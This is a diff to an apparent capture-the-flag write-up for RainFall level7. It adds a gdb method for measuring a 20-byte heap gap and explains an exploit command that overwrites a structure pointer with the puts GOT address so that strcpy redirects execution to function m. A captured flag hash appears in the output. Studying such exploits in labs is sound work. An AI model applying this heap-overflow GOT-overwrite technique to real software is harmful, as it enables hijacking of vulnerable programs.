@@ -43,6 +43,7 @@ GOT Address for puts: 0x08049928
 3. Calculate the Heap Offset
 
 Action: Determine the distance between ptr->field_4 and p->field_4. Why: We need to know how many bytes to write in argv[1] before we reach the pointer stored in the second structure. In this environment, the gap is 20 bytes.
+You can confirm this 20‑byte gap by running under `gdb`, printing the heap pointers for both structures, and subtracting their addresses (for example, with `p ptr->field_4` and `p p->field_4`).
 
 Execution
 We provide two arguments:
@@ -57,3 +58,8 @@ level7@RainFall:~$ ./level7 $(python -c 'print "A"*20 + "\x28\x99\x04\x08"') $(p
 5684af5cb4c8679958be4abe6373147ab52d95768e047820bf382e44fa8d8fb9
  - 1771012350
 ```
+
+In this command:
+
+- The first argument (`"A"*20 + "\x28\x99\x04\x08"`) overwrites the second structure’s pointer with the address of the `puts` GOT entry (`0x08049928`).
+- The second argument (`"\xf4\x84\x04\x08"`) is the address of `m`, which `strcpy` then writes into that GOT entry.
